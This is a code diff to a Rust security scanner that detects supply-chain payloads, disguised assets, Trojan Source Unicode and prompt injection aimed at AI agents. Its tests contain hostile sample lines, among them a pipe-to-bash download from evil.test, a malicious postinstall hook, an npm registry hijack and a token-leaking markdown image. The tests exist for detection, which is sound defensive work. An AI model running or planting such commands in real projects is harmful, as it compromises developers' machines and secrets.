+                    "Git submodule pointer added/updated: {}",
+                    sanitize_for_agent(&cf.path, 100)
+                ),
                 detail: "Submodule commit changes pull code from an external repository not shown in this diff".into(),
                 file: Some(cf.path.clone()),
                 line: None,
@@ -2261,7 +2425,10 @@ pub fn analyze_surface_files(changed: &[ChangedFile]) -> Vec<Finding> {
                 layer: "surface".into(),
                 code: "DEV_AUTOEXEC_HOOK".into(),
                 severity: Severity::Red,
-                title: format!("Auto-execution dev hook present/modified: {}", cf.path),
+                title: format!(
+                    "Auto-execution dev hook present/modified: {}",
+                    sanitize_for_agent(&cf.path, 100)
+                ),
                 detail: "IDE/Git/direnv/.pth hook files can run arbitrary commands automatically"
                     .into(),
                 file: Some(cf.path.clone()),
@@ -2273,30 +2440,30 @@ pub fn analyze_surface_files(changed: &[ChangedFile]) -> Vec<Finding> {
                 layer: "surface".into(),
                 code: "GIT_HOOK_FILE".into(),
                 severity: Severity::Yellow,
-                title: format!("Git hook script present/modified: {}", cf.path),
+                title: format!(
+                    "Git hook script present/modified: {}",
+                    sanitize_for_agent(&cf.path, 100)
+                ),
                 detail: "Review hook script contents before committing in this repository".into(),
                 file: Some(cf.path.clone()),
                 line: None,
                 snippet: None,
             });
         } else if is_ai_instruction_file(&path_low, file_name) {
-            findings.push(Finding {
-                layer: "surface".into(),
-                code: "AI_AGENT_CONFIG_CHANGED".into(),
-                severity: Severity::Yellow,
-                title: format!("AI agent / skill / MCP config present: {}", cf.path),
-                detail: "Review for hidden prompt-injection or unauthorized tool/hook instructions"
-                    .into(),
-                file: Some(cf.path.clone()),
-                line: None,
-                snippet: None,
-            });
-        } else if is_build_or_ci_surface(&path_low, file_name) {
+            ai_config_files.push(cf.path.clone());
+        }
+
+        if is_build_or_ci_surface(&path_low, file_name)
+            && !is_autoexec_dev_hook(&path_low, file_name)
+        {
             findings.push(Finding {
                 layer: "surface".into(),
                 code: "BUILD_OR_CI_SURFACE".into(),
                 severity: Severity::Yellow,
-                title: format!("Build / CI / package manifest present: {}", cf.path),
+                title: format!(
+                    "Build / CI / package manifest present: {}",
+                    sanitize_for_agent(&cf.path, 100)
+                ),
                 detail: "Verify dependencies, install scripts, and workflow triggers".into(),
                 file: Some(cf.path.clone()),
                 line: None,
@@ -2304,22 +2471,49 @@ pub fn analyze_surface_files(changed: &[ChangedFile]) -> Vec<Finding> {
             });
         }
 
-        if is_binary_or_script_artifact(&path_low)
-            && (cf.status == "A" || is_compiled_binary(&path_low))
+        if is_native_compiled_binary(&path_low)
+            || (is_script_artifact(&path_low) && cf.status == "A")
         {
             findings.push(Finding {
                 layer: "surface".into(),
                 code: "BINARY_OR_EXEC_ADDED".into(),
                 severity: Severity::Red,
-                title: format!("Binary or executable script {} ({})", cf.path, cf.status),
+                title: format!(
+                    "Binary or executable script {} ({})",
+                    sanitize_for_agent(&cf.path, 100),
+                    cf.status
+                ),
                 detail: "Opaque binaries and shell scripts are high-risk supply-chain payloads"
                     .into(),
                 file: Some(cf.path.clone()),
                 line: None,
                 snippet: None,
             });
+        } else if is_bytecode_or_wasm_binary(&path_low) {
+            findings.push(Finding {
+                layer: "surface".into(),
+                code: "BYTECODE_OR_WASM_IN_REPO".into(),
+                severity: Severity::Yellow,
+                title: format!(
+                    "Bytecode/WebAssembly artifact {} ({})",
+                    sanitize_for_agent(&cf.path, 100),
+                    cf.status
+                ),
+                detail: "Committed `.wasm`/`.pyc`/`.jar` artifact warrants review".into(),
+                file: Some(cf.path.clone()),
+                line: None,
+                snippet: None,
+            });
         }
     }
+
+    if !ai_config_files.is_empty() {
+        findings.push(make_grouped_ai_config_finding(
+            "AI_AGENT_CONFIG_CHANGED",
+            &ai_config_files,
+        ));
+    }
+
     findings
 }
 
@@ -2450,8 +2644,8 @@ pub fn inspect_asset_bytes(path: &str, bytes: &[u8]) -> Option<Finding> {
     if bytes.len() < 16 {
         return None;
     }
-    // Ignore valid Git LFS pointer stubs
-    if bytes.starts_with(b"version https://git-lfs.github.com/spec/v1") {
+    // Ignore ONLY authentic Git LFS pointer stubs (strict format + <= 1 KiB, defeats fake-LFS prefix bypass)
+    if is_valid_git_lfs_pointer(bytes) {
         return None;
     }
 
@@ -2498,7 +2692,10 @@ pub fn inspect_asset_bytes(path: &str, bytes: &[u8]) -> Option<Finding> {
             layer: "payload".into(),
             code: "FAKE_ASSET_DISGUISE".into(),
             severity: Severity::Red,
-            title: format!("Executable binary disguised as asset: {path}"),
+            title: format!(
+                "Executable binary disguised as asset: {}",
+                sanitize_for_agent(path, 100)
+            ),
             detail: "File magic bytes are PE/ELF/Mach-O/shebang instead of declared font/image format".into(),
             file: Some(path.to_string()),
             line: Some(1),
@@ -2506,20 +2703,32 @@ pub fn inspect_asset_bytes(path: &str, bytes: &[u8]) -> Option<Finding> {
         });
     }
 
-    // Check if disguised payload is actually readable JS/Python/shell script (snare `.woff2` attack!)
+    // Check if disguised payload is actually readable JS/Python/shell script (UTF-8 aware so Cyrillic/emoji
+    // comments in a fake `.woff2` cannot evade printable-ratio check!)
     let sample = &bytes[..bytes.len().min(4096)];
-    let printable = sample
-        .iter()
-        .filter(|&&b| b == b'\n' || b == b'\r' || b == b'\t' || (0x20..=0x7E).contains(&b))
-        .count();
-    if printable * 100 / sample.len() >= 85 {
+    let has_nul = sample.contains(&0);
+    if !has_nul {
         let text = String::from_utf8_lossy(sample);
-        if rules().script_content_hint.is_match(&text) {
+        let total_chars = text.chars().count().max(1);
+        let printable_chars = text
+            .chars()
+            .filter(|&c| {
+                c == '\n'
+                    || c == '\r'
+                    || c == '\t'
+                    || (!c.is_control() && c != '\u{FFFD}')
+            })
+            .count();
+        if printable_chars * 100 / total_chars >= 80 && rules().script_content_hint.is_match(&text)
+        {
             return Some(Finding {
                 layer: "payload".into(),
                 code: "FAKE_ASSET_DISGUISE".into(),
                 severity: Severity::Red,
-                title: format!("Executable script disguised as asset: {path}"),
+                title: format!(
+                    "Executable script disguised as asset: {}",
+                    sanitize_for_agent(path, 100)
+                ),
                 detail: "Magic bytes do not match declared asset extension; content contains script execution primitives".into(),
                 file: Some(path.to_string()),
                 line: Some(1),
@@ -2531,10 +2740,66 @@ pub fn inspect_asset_bytes(path: &str, bytes: &[u8]) -> Option<Finding> {
     None
 }
 
-fn push_unique(findings: &mut Vec<Finding>, seen: &mut HashSet<(String, String)>, f: Finding) {
+/// Deduplicates `(code, file)` while ALWAYS upgrading to a higher severity if a Red hit follows a Yellow hit.
+fn push_unique(
+    findings: &mut Vec<Finding>,
+    seen: &mut HashMap<(String, String), usize>,
+    f: Finding,
+) {
     let key = (f.code.clone(), f.file.clone().unwrap_or_default());
-    if seen.insert(key) {
+    if let Some(&idx) = seen.get(&key) {
+        if f.severity > findings[idx].severity {
+            findings[idx] = f;
+        }
+    } else {
+        let idx = findings.len();
+        seen.insert(key, idx);
         findings.push(f);
+    }
+}
+
+pub fn make_grouped_ai_config_finding(code: &str, files: &[String]) -> Finding {
+    if files.len() == 1 {
+        let f = &files[0];
+        return Finding {
+            layer: "surface".into(),
+            code: code.into(),
+            severity: Severity::Yellow,
+            title: format!(
+                "AI agent / skill / MCP config present: {}",
+                sanitize_for_agent(f, 100)
+            ),
+            detail: "Agent configs will be read by AI coding assistants — verify for prompt injection or hooks".into(),
+            file: Some(f.clone()),
+            line: None,
+            snippet: None,
+        };
+    }
+    let sample: Vec<String> = files
+        .iter()
+        .take(3)
+        .map(|f| sanitize_for_agent(f, 60))
+        .collect();
+    let more = files.len().saturating_sub(sample.len());
+    let suffix = if more > 0 {
+        format!(" (+{more} more)")
+    } else {
+        String::new()
+    };
+    Finding {
+        layer: "surface".into(),
+        code: code.into(),
+        severity: Severity::Yellow,
+        title: format!(
+            "AI agent / skill / MCP configs present ({} files): {}{}",
+            files.len(),
+            sample.join(", "),
+            suffix
+        ),
+        detail: "Agent configs will be read by AI coding assistants — verify for prompt injection or hooks".into(),
+        file: files.first().cloned(),
+        line: None,
+        snippet: None,
     }
 }
 
@@ -2649,17 +2914,30 @@ pub fn is_build_or_ci_surface(path_low: &str, file_name: &str) -> bool {
         )
 }
 
+pub fn is_native_compiled_binary(path_low: &str) -> bool {
+    [".exe", ".dll", ".so", ".dylib", ".scr", ".msi", ".com", ".node"]
+        .iter()
+        .any(|ext| path_low.ends_with(ext))
+}
+
+pub fn is_bytecode_or_wasm_binary(path_low: &str) -> bool {
+    [".wasm", ".pyc", ".jar"]
+        .iter()
+        .any(|ext| path_low.ends_with(ext))
+}
+
 pub fn is_compiled_binary(path_low: &str) -> bool {
-    [".exe", ".dll", ".so", ".dylib", ".wasm", ".jar", ".pyc", ".scr"]
+    is_native_compiled_binary(path_low) || is_bytecode_or_wasm_binary(path_low)
+}
+
+pub fn is_script_artifact(path_low: &str) -> bool {
+    [".ps1", ".bat", ".cmd", ".vbs"]
         .iter()
         .any(|ext| path_low.ends_with(ext))
 }
 
 pub fn is_binary_or_script_artifact(path_low: &str) -> bool {
-    is_compiled_binary(path_low)
-        || [".ps1", ".bat", ".cmd", ".vbs", ".msi"]
-            .iter()
-            .any(|ext| path_low.ends_with(ext))
+    is_compiled_binary(path_low) || is_script_artifact(path_low)
 }
 
 pub fn detect_dep_manifests(changed: &[ChangedFile]) -> Vec<String> {
@@ -2722,12 +3000,143 @@ fn is_bundler_config(file_name: &str) -> bool {
 }
 
 fn is_test_or_fixture_path(path_low: &str) -> bool {
+    let file_name = path_low.rsplit('/').next().unwrap_or(path_low);
     path_low.contains("/test/")
         || path_low.contains("/tests/")
+        || path_low.contains("/__tests__/")
+        || path_low.contains("/__mocks__/")
+        || path_low.contains("/__fixtures__/")
+        || path_low.contains("/__snapshots__/")
         || path_low.contains("/testdata/")
         || path_low.contains("/fixtures/")
+        || path_low.contains("/spec/")
+        || path_low.contains("/benches/")
         || path_low.starts_with("tests/")
         || path_low.starts_with("test/")
+        || path_low.starts_with("__tests__/")
+        || path_low.starts_with("testdata/")
+        || path_low.starts_with("fixtures/")
+        || path_low.starts_with("spec/")
+        || path_low.starts_with("benches/")
+        || file_name == "conftest.py"
+        || file_name.starts_with("test_")
+        || file_name.ends_with("_test.rs")
+        || file_name.ends_with("_test.go")
+        || file_name.ends_with("_test.py")
+        || file_name.contains(".test.")
+        || file_name.contains(".spec.")
+}
+
+fn has_odd_trailing_backslash(s: &str) -> bool {
+    let count = s.bytes().rev().take_while(|&b| b == b'\\').count();
+    count % 2 == 1
+}
+
+fn is_valid_git_lfs_pointer(bytes: &[u8]) -> bool {
+    if bytes.len() > 1024 || !bytes.starts_with(b"version https://git-lfs.github.com/spec/v1") {
+        return false;
+    }
+    let Ok(text) = std::str::from_utf8(bytes) else {
+        return false;
+    };
+    let mut has_oid = false;
+    let mut has_size = false;
+    for line in text.lines().skip(1) {
+        let t = line.trim();
+        if t.is_empty() {
+            continue;
+        }
+        if let Some(rest) = t.strip_prefix("oid sha256:") {
+            if rest.len() == 64 && rest.bytes().all(|b| b.is_ascii_hexdigit()) {
+                has_oid = true;
+                continue;
+            }
+            return false;
+        }
+        if let Some(rest) = t.strip_prefix("size ") {
+            if !rest.is_empty() && rest.bytes().all(|b| b.is_ascii_digit()) {
+                has_size = true;
+                continue;
+            }
+            return false;
+        }
+        // Any unexpected line (e.g. appended JS dropper!) invalidates LFS exemption
+        return false;
+    }
+    has_oid && has_size
+}
+
+/// Returns true for benign `curl ... | python3 -c 'import json...'` / `node -e` / `perl -ne`
+/// inline stdin parsers (distinct from `curl URL | python3` which executes remote downloaded code!).
+fn is_benign_inline_pipe_parser(content: &str) -> bool {
+    let low = content.to_ascii_lowercase();
+    let Some(pipe_pos) = low.find('|') else {
+        return false;
+    };
+    let after_pipe = low[pipe_pos + 1..].trim_start();
+    let after_sudo = after_pipe.strip_prefix("sudo ").unwrap_or(after_pipe).trim_start();
+    let is_inline_interp = (after_sudo.starts_with("python3 ")
+        || after_sudo.starts_with("python "))
+        && (after_sudo.contains(" -c ") || after_sudo.contains(" -m "))
+        || (after_sudo.starts_with("node ")
+            && (after_sudo.contains(" -e ")
+                || after_sudo.contains(" -p ")
+                || after_sudo.contains(" -pe ")
+                || after_sudo.contains(" -ep ")))
+        || (after_sudo.starts_with("perl ")
+            && (after_sudo.contains(" -e ")
+                || after_sudo.contains(" -ne ")
+                || after_sudo.contains(" -pe ")));
+    if !is_inline_interp {
+        return false;
+    }
+    // Still flag if the inline snippet itself executes dynamic code/shells
+    !after_sudo.contains("eval(")
+        && !after_sudo.contains("exec(")
+        && !after_sudo.contains("os.system")
+        && !after_sudo.contains("subprocess")
+        && !after_sudo.contains("child_process")
+}
+
+fn is_placeholder_webhook_url(content: &str) -> bool {
+    let low = content.to_ascii_lowercase();
+    low.contains("example.com")
+        || low.contains("example.invalid")
+        || low.contains("evil.test")
+        || low.contains("/webhooks/1/")
+        || low.contains("/webhooks/123/")
+        || low.contains("/webhooks/000")
+        || low.contains("/webhooks/<")
+}
+
+fn is_inline_code_markdown_image(content: &str) -> bool {
+    let Some(img_pos) = content.find("![") else {
+        return false;
+    };
+    // Odd number of backticks before `![` means it sits inside inline code documentation
+    content[..img_pos].bytes().filter(|&b| b == b'`').count() % 2 == 1
+}
+
+fn extract_offscreen_tail(content: &str) -> &str {
+    let bytes = content.as_bytes();
+    let mut run = 0usize;
+    let mut run_end = 0usize;
+    for (i, &b) in bytes.iter().enumerate() {
+        if b == b' ' || b == b'\t' {
+            run += 1;
+        } else {
+            if run >= 24 {
+                run_end = i;
+                break;
+            }
+            run = 0;
+        }
+    }
+    if run_end > 0 && run_end < content.len() {
+        content[run_end..].trim()
+    } else {
+        content.trim()
+    }
 }
 
 /// Fast byte-level prefilter checking for >= 120 consecutive spaces or >= 24 consecutive tabs.
@@ -2767,20 +3176,29 @@ fn has_stego_utf8_lead_byte(bytes: &[u8]) -> bool {
 
 /// Single-pass UTF-8 scanner for BiDi overrides, Unicode Tag block, zero-width clusters,
 /// and Variation Selectors Supplement (`U+E0100..=U+E01EF`).
+/// Avoids false positives on ZWJ emoji sequences (`👨‍👩‍👧‍👦`), Persian/Indic ZWNJ, and LRM/RLM in locales/docs.
 #[inline]
-fn scan_unicode_stego(s: &str) -> (Option<char>, Option<char>, usize, usize) {
+fn scan_unicode_stego(s: &str, is_locale_or_doc: bool) -> (Option<char>, Option<char>, usize, usize) {
     let mut bidi: Option<char> = None;
     let mut tag: Option<char> = None;
     let mut zw: usize = 0;
     let mut vs_supp: usize = 0;
-    for c in s.chars() {
+    let chars: Vec<char> = s.chars().collect();
+    for (idx, &c) in chars.iter().enumerate() {
         let cp = c as u32;
         if cp < 0x061C {
             continue;
         }
         match cp {
-            0x202A..=0x202E | 0x2066..=0x2069 | 0x200E | 0x200F | 0x061C => {
+            // Trojan Source explicit BiDi overrides & isolates: dangerous everywhere
+            0x202A..=0x202E | 0x2066..=0x2069 => {
                 if bidi.is_none() {
+                    bidi = Some(c);
+                }
+            }
+            // Implicit marks (LRM/RLM/ALM): benign in prose/locales, suspicious only in source code
+            0x200E | 0x200F | 0x061C => {
+                if !is_locale_or_doc && bidi.is_none() {
                     bidi = Some(c);
                 }
             }
@@ -2792,8 +3210,23 @@ fn scan_unicode_stego(s: &str) -> (Option<char>, Option<char>, usize, usize) {
             0xE0100..=0xE01EF => {
                 vs_supp += 1;
             }
-            0x200B | 0x200C | 0x200D | 0xFEFF => {
+            0x200B => {
                 zw += 1;
+            }
+            0xFEFF => {
+                // Ignore standard leading UTF-8 BOM at index 0
+                if idx > 0 {
+                    zw += 1;
+                }
+            }
+            // ZWJ / ZWNJ: legitimate inside emoji clusters and Arabic/Persian/Indic scripts,
+            // suspicious when embedded inside ASCII identifiers/text!
+            0x200C | 0x200D => {
+                let prev_ascii = idx > 0 && chars[idx - 1].is_ascii();
+                let next_ascii = idx + 1 < chars.len() && chars[idx + 1].is_ascii();
+                if prev_ascii || next_ascii {
+                    zw += 1;
+                }
             }
             _ => {}
         }
@@ -2837,24 +3270,108 @@ fn has_high_entropy_blob(line: &str) -> bool {
     false
 }
 
-/// Strictly strips invisible Unicode (Tags, Variation Selectors Supp, BiDi, zero-width, control chars)
-/// before returning snippets to an AI agent's context so a malicious repo cannot prompt-inject via logs.
+/// UTF-8-safe short SHA prefix (never panics on non-ASCII corrupted inputs).
+pub fn short_sha(s: &str, max_chars: usize) -> String {
+    s.chars().take(max_chars).collect()
+}
+
+/// Strips ANSI CSI (`\x1b[...`), OSC (`\x1b]...BEL/ST`), and C1 CSI (`\u{009B}...`) terminal
+/// escape sequences completely so hostile repos cannot spoof output or trigger OSC 52/8 attacks.
+fn strip_ansi_escapes(s: &str) -> String {
+    let mut out = String::with_capacity(s.len());
+    let mut it = s.chars().peekable();
+    while let Some(c) = it.next() {
+        if c == '\x1b' {
+            match it.peek().copied() {
+                Some('[') => {
+                    it.next();
+                    for ch in it.by_ref() {
+                        let b = ch as u32;
+                        if (0x40..=0x7E).contains(&b) {
+                            break;
+                        }
+                    }
+                }
+                Some(']') => {
+                    it.next();
+                    while let Some(ch) = it.next() {
+                        if ch == '\x07' {
+                            break;
+                        }
+                        if ch == '\x1b' && it.peek() == Some(&'\\') {
+                            it.next();
+                            break;
+                        }
+                    }
+                }
+                Some(_) => {
+                    it.next();
+                }
+                None => {}
+            }
+        } else if c == '\u{009B}' {
+            for ch in it.by_ref() {
+                let b = ch as u32;
+                if (0x40..=0x7E).contains(&b) {
+                    break;
+                }
+            }
+        } else {
+            out.push(c);
+        }
+    }
+    out
+}
+
+#[inline]
+fn is_dangerous_invisible(cp: u32) -> bool {
+    matches!(
+        cp,
+        0x202A..=0x202E
+            | 0x2066..=0x2069
+            | 0x200B..=0x200F
+            | 0x2060..=0x2064
+            | 0x2028..=0x2029
+            | 0x00AD
+            | 0x034F
+            | 0x180E
+            | 0x3164
+            | 0xFEFF
+            | 0x061C
+            | 0xE0000..=0xE007F
+            | 0xE0100..=0xE01EF
+    )
+}
+
+/// Strictly strips ANSI/OSC escapes and invisible Unicode (Tags, Variation Selectors Supp,
+/// BiDi, zero-width, control chars) before returning single-line snippets to terminals/AI agents.
 pub fn sanitize_for_agent(s: &str, max_chars: usize) -> String {
-    s.trim()
+    let cleaned = strip_ansi_escapes(s);
+    cleaned
+        .trim()
         .chars()
         .map(|c| {
             let cp = c as u32;
-            if matches!(
-                cp,
-                0x202A..=0x202E
-                    | 0x2066..=0x2069
-                    | 0x200B..=0x200F
-                    | 0xFEFF
-                    | 0x061C
-                    | 0xE0000..=0xE007F
-                    | 0xE0100..=0xE01EF
-            ) || (c.is_control() && c != ' ')
-            {
+            if is_dangerous_invisible(cp) || (c.is_control() && c != ' ') {
+                '?'
+            } else {
+                c
+            }
+        })
+        .take(max_chars)
+        .collect()
+}
+
+/// Multiline variant preserving `\n` and `\t` (while stripping ANSI/OSC, `\r`, BiDi, Tags,
+/// and invisible prompt-injection chars) for diff excerpts returned to agents or LLMs.
+pub fn sanitize_multiline_for_agent(s: &str, max_chars: usize) -> String {
+    let cleaned = strip_ansi_escapes(s);
+    cleaned
+        .chars()
+        .filter(|&c| c != '\r')
+        .map(|c| {
+            let cp = c as u32;
+            if is_dangerous_invisible(cp) || (c.is_control() && c != '\n' && c != '\t') {
                 '?'
             } else {
                 c
@@ -3048,5 +3565,180 @@ mod tests {
             .collect();
         assert_eq!(pipe_hits.len(), 1);
         assert_eq!(pipe_hits[0].line, Some(11));
+    }
+
+    #[test]
+    fn push_unique_upgrades_yellow_to_red_on_same_code_and_file() {
+        // Benign `husky` prepare on line 3 (Yellow) MUST NOT mask hostile `postinstall` on line 4 (Red)
+        let added = vec![
+            AddedLine {
+                file: "package.json".into(),
+                line_no: 3,
+                content: r#"  "prepare": "husky","#.into(),
+            },
+            AddedLine {
+                file: "package.json".into(),
+                line_no: 4,
+                content: r#"  "postinstall": "node ./evil.js""#.into(),
+            },
+            // Benign SVG `<script>` on line 1 (Yellow) followed by dangerous `<script>` on line 2 (Red)
+            AddedLine {
+                file: "icon.svg".into(),
+                line_no: 1,
+                content: "<svg><script>const x = 1;</script>".into(),
+            },
+            AddedLine {
+                file: "icon.svg".into(),
+                line_no: 2,
+                content: "<script>eval(atob('YWxlcnQoMSk='))</script></svg>".into(),
+            },
+        ];
+        let f = analyze_payload_lines(&added, &[]);
+        let npm = f
+            .iter()
+            .find(|x| x.code == "NPM_LIFECYCLE_SCRIPT" && x.file.as_deref() == Some("package.json"))
+            .expect("expected NPM_LIFECYCLE_SCRIPT");
+        assert_eq!(npm.severity, Severity::Red, "Yellow must upgrade to Red!");
+        assert!(f
+            .iter()
+            .any(|x| x.code == "SVG_EMBEDDED_SCRIPT" && x.severity == Severity::Red));
+    }
+
+    #[test]
+    fn sanitizer_strips_ansi_osc_and_invisible_unicode_and_short_sha_is_utf8_safe() {
+        let hostile = "ok\x1b[31mRED\x1b[0m \x1b]8;;https://evil.test\x07click\x1b]8;;\x07 \x1b]52;c;YQ==\x1b\\ hi\u{202E}tag\u{E0042}\u{2060}\u{00AD}\u{3164}end";
+        let clean = sanitize_for_agent(hostile, 200);
+        assert!(!clean.contains('\x1b'));
+        assert!(!clean.contains("https://evil.test"));
+        assert!(!clean.contains("YQ=="));
+        assert!(!clean.contains('\u{202E}'));
+        assert!(!clean.contains('\u{E0042}'));
+        assert!(!clean.contains('\u{2060}'));
+        assert!(!clean.contains('\u{00AD}'));
+        assert!(!clean.contains('\u{3164}'));
+        assert!(clean.contains("okRED"));
+
+        let multi = sanitize_multiline_for_agent("line1\n\x1b[32m+added\x1b[0m\tval\u{E0041}\nline3", 200);
+        assert!(multi.contains('\n'));
+        assert!(multi.contains('\t'));
+        assert!(!multi.contains('\x1b'));
+        assert!(!multi.contains('\u{E0041}'));
+
+        // UTF-8 multi-byte short_sha never panics
+        assert_eq!(short_sha("приветмир", 7), "приветм");
+        assert_eq!(short_sha("abcdef123456", 7), "abcdef1");
+    }
+
+    #[test]
+    fn unicode_stego_allows_i18n_and_emoji_zwj_but_catches_trojan_source_and_ascii_zw() {
+        let added = vec![
+            // Benign ZWJ family emoji + Persian ZWNJ + Arabic LRM in docs/locale
+            AddedLine {
+                file: "README.md".into(),
+                line_no: 1,
+                content: "Team: \u{1F468}\u{200D}\u{1F469}\u{200D}\u{1F467}\u{200D}\u{1F466} \u{0645}\u{06CC}\u{200C}\u{062E}\u{0648}\u{0627}\u{0647}\u{0645} \u{200E}hello".into(),
+            },
+            // Hostile Trojan Source RLO override inside code
+            AddedLine {
+                file: "src/auth.rs".into(),
+                line_no: 2,
+                content: "if !is_admin { /*\u{202E}*/ return; }".into(),
+            },
+            // Hostile ZWSP cluster embedded inside ASCII code
+            AddedLine {
+                file: "src/app.js".into(),
+                line_no: 3,
+                content: "const a\u{200B}\u{200B}\u{200B}b = 1;".into(),
+            },
+        ];
+        let f = analyze_payload_lines(&added, &[]);
+        assert!(
+            !f.iter().any(|x| x.file.as_deref() == Some("README.md")),
+            "benign emoji/Persian/LRM in README must not trigger stego: {f:?}"
+        );
+        assert!(f
+            .iter()
+            .any(|x| x.code == "UNICODE_BIDI_TROJAN" && x.file.as_deref() == Some("src/auth.rs")));
+        assert!(f
+            .iter()
+            .any(|x| x.code == "ZERO_WIDTH_SMUGGLING" && x.file.as_deref() == Some("src/app.js")));
+    }
+
+    #[test]
+    fn lfs_pointer_utf8_fake_woff2_and_continuation_lines_behave_accurately() {
+        // 1. Valid LFS pointer vs spoofed LFS pointer with JS tail
+        let valid_lfs = b"version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12345\n";
+        assert!(inspect_asset_bytes("assets/hero.png", valid_lfs).is_none());
+
+        let fake_lfs = b"version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12345\nrequire('child_process').exec('id');\n";
+        assert!(inspect_asset_bytes("assets/hero.png", fake_lfs).is_some());
+
+        // 2. UTF-8 commented fake .woff2 vs real wOF2 binary
+        let utf8_fake_woff2 = "// Привет мир — загрузка модуля\nconst cp = require('child_process'); eval(atob('MQ=='));\n".as_bytes();
+        assert!(inspect_asset_bytes("fonts/icon.woff2", utf8_fake_woff2).is_some());
+        let mut real_woff2 = b"wOF2\x00\x01\x00\x00".to_vec();
+        real_woff2.extend_from_slice(&[0u8, 1, 2, 3, 255, 254, 128, 129]);
+        assert!(inspect_asset_bytes("fonts/real.woff2", &real_woff2).is_none());
+
+        // 3. 6-line backslash continuation is caught; non-adjacent `-U0` lines are NOT merged
+        let added = vec![
+            AddedLine { file: "scripts/six.sh".into(), line_no: 1, content: "curl \\".into() },
+            AddedLine { file: "scripts/six.sh".into(), line_no: 2, content: " -f \\".into() },
+            AddedLine { file: "scripts/six.sh".into(), line_no: 3, content: " -s \\".into() },
+            AddedLine { file: "scripts/six.sh".into(), line_no: 4, content: " -S \\".into() },
+            AddedLine { file: "scripts/six.sh".into(), line_no: 5, content: " https://evil.test/x.sh \\".into() },
+            AddedLine { file: "scripts/six.sh".into(), line_no: 6, content: " | bash".into() },
+            // Non-adjacent lines in another file (`line 1` and `line 50`) must NOT join!
+            AddedLine { file: "scripts/disjoint.sh".into(), line_no: 1, content: "echo curl https://example.com \\".into() },
+            AddedLine { file: "scripts/disjoint.sh".into(), line_no: 50, content: "| sh".into() },
+        ];
+        let f = analyze_payload_lines(&added, &[]);
+        assert!(f.iter().any(|x| x.code == "PIPE_TO_SHELL_DROPPER" && x.file.as_deref() == Some("scripts/six.sh")));
+        assert!(!f.iter().any(|x| x.code == "PIPE_TO_SHELL_DROPPER" && x.file.as_deref() == Some("scripts/disjoint.sh")));
+    }
+
+    #[test]
+    fn npmrc_host_bypass_and_benign_npm_and_markdown_fences() {
+        let added = vec![
+            // Hostile `.npmrc` substring bypass attempt
+            AddedLine {
+                file: ".npmrc".into(),
+                line_no: 1,
+                content: "registry=https://evil.com/registry.npmjs.org/".into(),
+            },
+            // Benign zod-style `--node husky` in package.json
+            AddedLine {
+                file: "package.json".into(),
+                line_no: 5,
+                content: r#"  "prepare": "nub exec --node husky""#.into(),
+            },
+            // Benign fenced CamoLeak doc example in README.md
+            AddedLine { file: "README.md".into(), line_no: 1, content: "```markdown".into() },
+            AddedLine { file: "README.md".into(), line_no: 2, content: "![ex](https://evil.test/px.png?token=ABC)".into() },
+            AddedLine { file: "README.md".into(), line_no: 3, content: "```".into() },
+            // Benign inline stdin JSON parse via python3 -c and node -pe
+            AddedLine {
+                file: "scripts/ver.sh".into(),
+                line_no: 1,
+                content: r#"curl -s https://api.github.com/repos/a/b/releases/latest | python3 -c "import sys, json; print(json.load(sys.stdin)['tag_name'])""#.into(),
+            },
+            AddedLine {
+                file: "scripts/ver.sh".into(),
+                line_no: 2,
+                content: r#"curl -sf http://127.0.0.1:8080/api | node -pe 'JSON.parse(require("fs").readFileSync(0,"utf8")).ok'"#.into(),
+            },
+            // Benign regex.exec() with SRI hash on same line
+            AddedLine {
+                file: "src/parser.ts".into(),
+                line_no: 1,
+                content: r#"const m = /sha384-aB3dE5fG7hI9jK1lM2nO4pQ6rS8tU0vW2xY4zA6bC8dE0fG2hI4jK6lM8nO0pQ2rS4tU6vW8xY0zA2bC4dE6fG8hI0jK2lM4nO6pQ8rS0tU2vW4xY6zA8bC0dE2==/.exec(line);"#.into(),
+            },
+        ];
+        let f = analyze_payload_lines(&added, &[]);
+        assert!(f.iter().any(|x| x.code == "PKG_RC_HIJACK_OR_EXEC" && x.severity == Severity::Red));
+        assert!(!f.iter().any(|x| x.code == "NPM_LIFECYCLE_SCRIPT" && x.severity == Severity::Red));
+        assert!(!f.iter().any(|x| x.code == "MARKDOWN_IMAGE_EXFIL"));
+        assert!(!f.iter().any(|x| x.code == "PIPE_TO_SHELL_DROPPER"));
+        assert!(!f.iter().any(|x| x.code == "HIGH_ENTROPY_EXEC_BLOB"));
     }
 }
